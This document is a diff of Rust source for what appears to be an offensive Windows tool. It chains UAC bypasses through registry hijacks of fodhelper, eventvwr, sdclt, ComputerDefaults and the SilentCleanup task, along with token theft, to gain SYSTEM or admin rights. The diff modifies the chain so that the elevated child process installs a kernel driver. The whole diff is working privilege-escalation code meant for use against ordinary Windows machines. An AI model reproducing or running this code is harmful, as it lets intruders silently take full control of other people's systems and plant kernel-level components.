@@ -135,6 +135,13 @@ pub mod windows {
 
         info!("[privesc] Starting Windows escalation chain...");
 
+        // Helper: get our exe path with --install-driver flag
+        let exe_with_flag = || -> String {
+            let exe = std::env::current_exe()
+                .unwrap_or_else(|_| PathBuf::from("ztl.exe"));
+            format!("{} --install-driver", exe.display())
+        };
+
         // ── Technique 1: Token Theft (most powerful, no prompts) ─────────
         match steal_system_token() {
             Ok(()) => {
@@ -149,9 +156,11 @@ pub mod windows {
         // ── Technique 2: SilentCleanup task (SYSTEM, no UAC) ────────────
         match silent_cleanup_abuse().await {
             Ok(()) => {
-                tokio::time::sleep(std::time::Duration::from_secs(3)).await;
-                if is_elevated() || is_system() {
-                    info!("[privesc] ✓ SilentCleanup → SYSTEM");
+                // SilentCleanup runs our exe as SYSTEM with --install-driver
+                // Wait for child to install the driver
+                use crate::kernel::cli_driver_installer;
+                if cli_driver_installer::wait_for_child_driver(15).await {
+                    info!("[privesc] ✓ SilentCleanup → SYSTEM (driver installed by child)");
                     return super::PrivLevel::System;
                 }
             }
@@ -161,8 +170,11 @@ pub mod windows {
         // ── Technique 3: fodhelper registry hijack (admin, no prompt) ────
         match fodhelper_bypass().await {
             Ok(()) => {
-                tokio::time::sleep(std::time::Duration::from_secs(3)).await;
-                if is_elevated() { info!("[privesc] ✓ fodhelper bypass → Admin"); return super::PrivLevel::Admin; }
+                use crate::kernel::cli_driver_installer;
+                if cli_driver_installer::wait_for_child_driver(15).await {
+                    info!("[privesc] ✓ fodhelper → Admin (driver installed by child)");
+                    return super::PrivLevel::Admin;
+                }
             }
             Err(e) => debug!("[privesc] fodhelper failed: {}", e),
         }
@@ -170,8 +182,11 @@ pub mod windows {
         // ── Technique 4: eventvwr registry hijack ────────────────────────
         match eventvwr_bypass().await {
             Ok(()) => {
-                tokio::time::sleep(std::time::Duration::from_secs(3)).await;
-                if is_elevated() { info!("[privesc] ✓ eventvwr bypass → Admin"); return super::PrivLevel::Admin; }
+                use crate::kernel::cli_driver_installer;
+                if cli_driver_installer::wait_for_child_driver(15).await {
+                    info!("[privesc] ✓ eventvwr → Admin (driver installed by child)");
+                    return super::PrivLevel::Admin;
+                }
             }
             Err(e) => debug!("[privesc] eventvwr failed: {}", e),
         }
@@ -179,8 +194,11 @@ pub mod windows {
         // ── Technique 5: sdclt /kickoffelev ──────────────────────────────
         match sdclt_bypass().await {
             Ok(()) => {
-                tokio::time::sleep(std::time::Duration::from_secs(3)).await;
-                if is_elevated() { info!("[privesc] ✓ sdclt bypass → Admin"); return super::PrivLevel::Admin; }
+                use crate::kernel::cli_driver_installer;
+                if cli_driver_installer::wait_for_child_driver(15).await {
+                    info!("[privesc] ✓ sdclt → Admin (driver installed by child)");
+                    return super::PrivLevel::Admin;
+                }
             }
             Err(e) => debug!("[privesc] sdclt failed: {}", e),
         }
@@ -188,8 +206,11 @@ pub mod windows {
         // ── Technique 6: ComputerDefaults hijack ─────────────────────────
         match computer_defaults_bypass().await {
             Ok(()) => {
-                tokio::time::sleep(std::time::Duration::from_secs(3)).await;
-                if is_elevated() { info!("[privesc] ✓ ComputerDefaults bypass → Admin"); return super::PrivLevel::Admin; }
+                use crate::kernel::cli_driver_installer;
+                if cli_driver_installer::wait_for_child_driver(15).await {
+                    info!("[privesc] ✓ ComputerDefaults → Admin (driver installed by child)");
+                    return super::PrivLevel::Admin;
+                }
             }
             Err(e) => debug!("[privesc] ComputerDefaults failed: {}", e),
         }
@@ -366,11 +387,12 @@ pub mod windows {
             .map_err(|e| format!("exe path: {}", e))?
             .to_string_lossy().to_string();
 
-        // Write our command to the IsolatedCommand registry value
+        // Write our command with --install-driver flag
+        let cmd_with_flag = format!("{} --install-driver", exe);
         uac_set_registry_command(
             r"Software\Classes\exefile\Shell\runas\command",
             "IsolatedCommand",
-            &exe,
+            &cmd_with_flag,
         )?;
 
         // Trigger sdclt.exe with /kickoffelev — it reads IsolatedCommand and auto-elevates
@@ -405,7 +427,9 @@ pub mod windows {
             .map_err(|e| format!("exe path: {}", e))?
             .to_string_lossy().to_string();
 
-        uac_set_registry_command(reg_key, "", &exe)?;
+        // Launch with --install-driver so elevated child installs kernel driver
+        let cmd_with_flag = format!("{} --install-driver", exe);
+        uac_set_registry_command(reg_key, "", &cmd_with_flag)?;
         uac_set_registry_command(reg_key, "DelegateExecute", "")?;
 
         let _ = std::process::Command::new("cmd.exe")
